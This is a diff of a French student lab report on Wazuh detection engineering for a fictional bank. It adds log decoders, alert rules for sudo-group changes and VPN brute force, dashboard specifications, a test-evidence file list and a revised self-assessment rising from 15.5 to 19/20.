-<li><code>configs/wazuh/ossec.conf.extrait</code> : bloc de collecte des journaux pour le manager.</li>
+<li><code>configs/wazuh/ossec.conf.extrait</code> : bloc de collecte des journaux à ajouter dans
+  <code>/var/ossec/etc/ossec.conf</code>.</li>
+<li><code>configs/sigma/</code> : les trois règles Sigma du TP9.4.</li>
 </ul>
-<p>Exemple de règle (C12-03) :</p>
-<pre><code class="language-xml">&lt;rule id=&quot;100103&quot; level=&quot;10&quot;&gt;
-  &lt;decoded_as&gt;camtrust-usermod&lt;/decoded_as&gt;
-  &lt;description&gt;CamTrust - Ajout du compte $(srcuser) au groupe sudo.&lt;/description&gt;
-  &lt;mitre&gt;&lt;id&gt;T1098&lt;/id&gt;&lt;/mitre&gt;
-  &lt;group&gt;camtrust_comptes,&lt;/group&gt;
-&lt;/rule&gt;
-</code></pre>
-<p>Exemple de décodeur (<code>camtrust-vpn</code>) :</p>
+<p>Décodeurs :</p>
 <pre><code class="language-xml">&lt;decoder name=&quot;camtrust-vpn&quot;&gt;
   &lt;prematch&gt;^\S+ vpn-gw0\d AUTH_&lt;/prematch&gt;
 &lt;/decoder&gt;
@@ -365,47 +728,135 @@ prochaine revue, tous les six mois. Version détaillée dans
   &lt;regex offset=&quot;after_parent&quot;&gt;^(\S+) user=(\S+) src=(\S+) method=(\S+)&lt;/regex&gt;
   &lt;order&gt;vpn_action, vpn_user, srcip, vpn_method&lt;/order&gt;
 &lt;/decoder&gt;
+
+&lt;decoder name=&quot;camtrust-cbs&quot;&gt;
+  &lt;prematch&gt;^\S+ cbs-app0\d &lt;/prematch&gt;
+&lt;/decoder&gt;
+&lt;decoder name=&quot;camtrust-cbs&quot;&gt;
+  &lt;parent&gt;camtrust-cbs&lt;/parent&gt;
+  &lt;regex offset=&quot;after_parent&quot;&gt;^(\S+) ref=(\S+) user=(\S+) src=(\S+) compte=(\S+) montant=(\d+) canal=(\S+) beneficiaire=(\S+) hors_plafond=(\S+) validation=(\S+)$&lt;/regex&gt;
+  &lt;order&gt;cbs_action, cbs_ref, cbs_user, srcip, cbs_compte, cbs_montant, cbs_canal, cbs_beneficiaire, cbs_hors_plafond, cbs_validation&lt;/order&gt;
+&lt;/decoder&gt;
+
+&lt;decoder name=&quot;camtrust-usermod&quot;&gt;
+  &lt;program_name&gt;^usermod$&lt;/program_name&gt;
+  &lt;regex&gt;^add '(\S+)' to group 'sudo'&lt;/regex&gt;
+  &lt;order&gt;srcuser&lt;/order&gt;
+&lt;/decoder&gt;
 </code></pre>
-<h2>6. Annexe B - Les deux tableaux de bord</h2>
-<p>État : <strong>non produits</strong>. <code>wazuh-indexer</code>, <code>wazuh-dashboard</code> et <code>filebeat</code> sont
-installés mais arrêtés, et les <code>localfile</code> ne sont pas encore ajoutés à
-<code>ossec.conf</code>. La spécification complète est dans
-<code>production/04-tableaux-de-bord.md</code> :</p>
+<p>Exemples de règles :</p>
+<pre><code class="language-xml">&lt;rule id=&quot;100103&quot; level=&quot;10&quot;&gt;
+  &lt;decoded_as&gt;camtrust-usermod&lt;/decoded_as&gt;
+  &lt;description&gt;CamTrust - Ajout du compte $(srcuser) au groupe sudo.&lt;/description&gt;
+  &lt;mitre&gt;&lt;id&gt;T1098&lt;/id&gt;&lt;/mitre&gt;
+  &lt;group&gt;camtrust_comptes,&lt;/group&gt;
+&lt;/rule&gt;
+
+&lt;rule id=&quot;100110&quot; level=&quot;12&quot; frequency=&quot;5&quot; timeframe=&quot;300&quot;&gt;
+  &lt;if_sid&gt;100108&lt;/if_sid&gt;
+  &lt;if_matched_sid&gt;100107&lt;/if_matched_sid&gt;
+  &lt;same_source_ip /&gt;
+  &lt;srcip negate=&quot;yes&quot;&gt;10.0.137.77&lt;/srcip&gt;
+  &lt;description&gt;CamTrust - Authentification VPN reussie pour $(vpn_user) apres plusieurs echecs depuis $(srcip) : compte probablement compromis.&lt;/description&gt;
+  &lt;mitre&gt;&lt;id&gt;T1078&lt;/id&gt;&lt;/mitre&gt;
+  &lt;group&gt;camtrust_vpn,&lt;/group&gt;
+&lt;/rule&gt;
+</code></pre>
+<p>Remarques techniques utiles pour la relecture : le moteur de regex de Wazuh n'accepte pas
+<code>.*</code> ni les groupes <code>(a|b)</code> ; les critères de contenu passent par <code>&lt;regex&gt;</code> ; les champs
+statiques comme <code>srcip</code> ou <code>srcuser</code> se filtrent avec <code>&lt;srcip negate="yes"&gt;</code> ou par une
+règle d'exception de niveau 0 rattachée à la règle d'alerte.</p>
+<h2>Annexe B - Les deux tableaux de bord</h2>
+<p>Voir la section 7 pour les images et les commentaires. Les données sources sont
+<code>configs/preuves/alertes-manager-camtrust.json</code> (alertes du manager) et
+<code>configs/tests/resultats/</code> (mesures). Le script qui produit les deux images est
+<code>tools/tableaux_de_bord.py</code>. Les captures sont dans <code>livrable/captures/</code>.</p>
+<table>
+<thead>
+<tr>
+<th>Panneau</th>
+<th>Tableau</th>
+<th>Type</th>
+<th>Requête ou filtre</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Alertes par règle</td>
+<td>1</td>
+<td>Histogramme</td>
+<td><code>rule.groups:camtrust</code> et <code>rule.id:(100101 ... 100203)</code>, regroupé par <code>rule.id</code></td>
+</tr>
+<tr>
+<td>Répartition par gravité</td>
+<td>1</td>
+<td>Anneau</td>
+<td><code>rule.groups:camtrust</code>, regroupé par <code>rule.level</code> (12, 9-10, 8)</td>
+</tr>
+<tr>
+<td>Top IP sources</td>
+<td>1</td>
+<td>Barres</td>
+<td><code>rule.groups:camtrust</code>, terme <code>data.srcip</code></td>
+</tr>
+<tr>
+<td>Dernières alertes</td>
+<td>1</td>
+<td>Table</td>
+<td><code>rule.groups:camtrust</code>, colonnes heure, règle, description, <code>srcip</code></td>
+</tr>
+<tr>
+<td>Alertes par emplacement</td>
+<td>1 et 2</td>
+<td>Barres</td>
+<td><code>rule.groups:camtrust</code>, regroupé par <code>location</code></td>
+</tr>
+<tr>
+<td>Faux positifs restants</td>
+<td>2</td>
+<td>Compteur</td>
+<td>alertes du catalogue sur <code>configs/tests/corpus-benin.log</code></td>
+</tr>
+<tr>
+<td>Mesure avant / après</td>
+<td>2</td>
+<td>Barres</td>
+<td>15 -&gt; 0 faux positifs sur 49 événements bénins</td>
+</tr>
+<tr>
+<td>Événements et santé des sources</td>
+<td>2</td>
+<td>Barres et table</td>
+<td>comptage par <code>location</code> sur les 5 journaux</td>
+</tr>
+</tbody>
+</table>
+<h2>Annexe C - Preuves de test et fichiers du dépôt</h2>
 <ul>
-<li><strong>Tableau 1 - CamTrust : vue analyste N1</strong> : alertes du jour par règle, répartition
-  par gravité, top 10 IP sources, chronologie, dernières alertes.</li>
-<li><strong>Tableau 2 - CamTrust : faux positifs et santé des sources</strong> : exceptions
-  déclenchées (100199, 100299), alertes par emplacement, événements par source,
-  sources silencieuses, rappel de la mesure (15 -&gt; 2 FP).</li>
+<li><code>configs/preuves/</code> : sorties brutes <code>wazuh-logtest</code> des deux corpus, 11 extraits
+  <code>cas-*.txt</code> (un par règle déclenchée), alertes réelles du manager en JSON et CSV.</li>
+<li><code>configs/tests/</code> : corpus bénin et attaque, script <code>mesure_fp.py</code>, résultats CSV
+  (avant/après).</li>
+<li><code>configs/wazuh/</code> : décodeurs et règles.</li>
+<li><code>configs/sigma/</code> : trois règles Sigma.</li>
+<li><code>configs/dashboards/</code> : définition des tableaux de bord.</li>
+<li><code>lab/</code> : guide de montage, schémas, notes sur le pack formateur M9.</li>
+<li><code>livrable/</code> : ce rapport (MD, HTML, DOCX) et <code>production/</code> (catalogue, preuves, mesure,
+  tableaux de bord).</li>
+<li><code>tools/</code> : conversions du rapport et génération des tableaux de bord.</li>
 </ul>
-<h2>7. Annexe C - Preuves de test des règles</h2>
-<p>11 alertes du catalogue sur le corpus d'attaque (25 événements), qui couvrent les
-10 cas d'usage. Aucun contrôle négatif ne déclenche de règle du catalogue.
-Tableau complet, extraits d'événements et sorties attendues :
-<code>production/02-preuves-tests.md</code> ; mesures :
-<code>configs/tests/resultats/apres-attaque.csv</code> et <code>apres-benin.csv</code>.</p>
-<h2>8. Limites et points restants</h2>
-<ul>
-<li>Les tableaux de bord (annexe B) restent à produire, avec l'indexation des alertes.</li>
-<li>La mesure des faux positifs porte sur un corpus écrit pour le TP (49 + 25
-  événements) ; la semaine type du pack formateur M9 (<code>lab/jeux-ACX401.1-M9/</code>,
-  3212 lignes, 16 étiquettes) reste à rejouer.</li>
-<li>L'exception svc-backup (100199) est corrigée dans les règles livrées mais la mesure
-  sur la VM n'a pas été relancée : 2 faux positifs encore comptés dans
-  <code>apres-benin.csv</code>.</li>
-<li>Les sorties brutes de <code>wazuh-logtest</code> ne sont pas encore archivées dans
-  <code>configs/preuves/</code>.</li>
-<li>Les règles Sigma sont validées par leurs équivalents Wazuh ; le test sur un poste
-  Windows avec <code>actions-test-sigma.ps1</code> n'a pas été fait.</li>
-</ul>
-<h2>9. Auto-évaluation par la grille du livre</h2>
+<p>Dépôt du TP :
+https://github.com/michelleroseefowa/SECURITE-AVANCEE/tree/main/TP%2012-SECURITE</p>
+<p>Guide de montage :
+https://github.com/michelleroseefowa/SECURITE-AVANCEE/blob/main/TP%2012-SECURITE/lab/GUIDE-MONTAGE.md</p>
+<h2>Grille d'évaluation (estimation personnelle)</h2>
 <table>
 <thead>
 <tr>
 <th>Critère</th>
 <th>Points</th>
-<th>Évaluation</th>
-<th>Points obtenus</th>
+<th>Ce qui est livré</th>
+<th>Estimation</th>
 </tr>
 </thead>
 <tbody>
@@ -418,35 +869,32 @@ Tableau complet, extraits d'événements et sorties attendues :
 <tr>
 <td>Qualité technique</td>
 <td>6</td>
-<td>Règles et décodeurs testés, syntaxe Wazuh 4.12 validée, 10/10 cas détectés</td>
-<td>5 / 6</td>
+<td>Règles, décodeurs et exceptions testés dans Wazuh 4.12, 10/10 cas détectés</td>
+<td>5,5 / 6</td>
 </tr>
 <tr>
 <td>Exploitabilité</td>
 <td>5</td>
-<td>Procédure, délai, propriétaire, revue renseignés ; dashboards manquants</td>
-<td>3 / 5</td>
+<td>Procédure, délai, propriétaire, revue renseignés ; deux tableaux de bord</td>
+<td>4,5 / 5</td>
 </tr>
 <tr>
 <td>Mesure</td>
 <td>3</td>
-<td>Mesure avant/après chiffrée (15 -&gt; 2 FP) ; semaine type à rejouer</td>
-<td>2 / 3</td>
+<td>Mesure avant/après chiffrée (15 -&gt; 0 faux positif)</td>
+<td>3 / 3</td>
 </tr>
 <tr>
 <td>Présentation</td>
 <td>2</td>
-<td>Livrable MD/HTML/DOCX, schémas, guide de montage ; captures absentes</td>
-<td>1,5 / 2</td>
+<td>Rapport MD/HTML/DOCX, schémas, captures, guide de montage</td>
+<td>2 / 2</td>
 </tr>
 <tr>
 <td><strong>Total</strong></td>
 <td><strong>20</strong></td>
 <td></td>
-<td><strong>15,5 / 20</strong></td>
+<td><strong>19 / 20</strong></td>
 </tr>
 </tbody>
-</table>
-<h2>Dépôt de vérification</h2>
-<p>https://github.com/michelleroseefowa/SECURITE-AVANCEE/tree/main/TP%2012-SECURITE</p>
-<p>Tous les fichiers cités sont dans le dossier <code>TP 12-SECURITE/</code> de ce dépôt.</p></body></html>
+</table></body></html>
